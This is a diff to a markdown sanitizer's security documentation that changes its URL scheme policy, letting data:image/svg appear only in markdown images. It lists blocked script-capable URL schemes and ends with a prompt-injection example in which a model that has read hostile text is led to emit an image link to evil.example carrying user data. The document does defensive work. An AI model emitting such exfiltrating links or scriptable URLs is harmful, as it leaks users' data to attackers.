@@ -9,8 +9,8 @@ HTML is escaped, dangerous URL schemes are neutralized, and every link is
 
 ## 1. URL policy
 
-Applied uniformly to links, URI autolinks, images, and sanitized URL attributes.
-A blocked URL becomes `#`.
+Applied to links, URI autolinks, images, and sanitized URL attributes. A blocked URL
+becomes `#`. The one difference: a markdown image may be a `data:image/svg` URL.
 
 **Never allowed, non-overridable** — `allowSchemes` cannot re-enable these, the
 same way allowlisting `<script>` cannot re-enable it:
@@ -19,8 +19,8 @@ same way allowlisting `<script>` cannot re-enable it:
 - `vbscript:`
 - `data:text/html`
 - `data:text/javascript`
-- the scriptable `data:` media types on the **href** path — `data:image/svg`,
-  `data:application/xhtml`, `data:text/xml`, …
+- the scriptable `data:` media types: `data:application/xhtml`, `data:text/xml`, …, and
+  `data:image/svg` everywhere except in a markdown image
 
 **Overridable-blocked** — currently just `file:`. Re-enable with bare scheme
 names, no colon, matched case-insensitively:
@@ -37,8 +37,8 @@ disclosure then becomes the embedder's responsibility.
 outside the built-in blocklist (`vscode:`, `ftp:`, `mailto:`, …) already render
 and are unaffected.
 
-**Images** keep their own allowlist: `http(s)`, `data:image/` (SVG included: a browser
-runs no script in an SVG loaded through `<img>`), and relative paths.
+**Markdown images** also keep `data:image/svg`: a browser runs no script in an SVG loaded
+through `<img>`. On an `<img>` written as raw HTML it is blocked.
 
 **Blocking script is not enough.** Images still load from any origin, and a model that has
 read hostile text can be made to write `![](https://evil.example/?q=<user data>)`. The
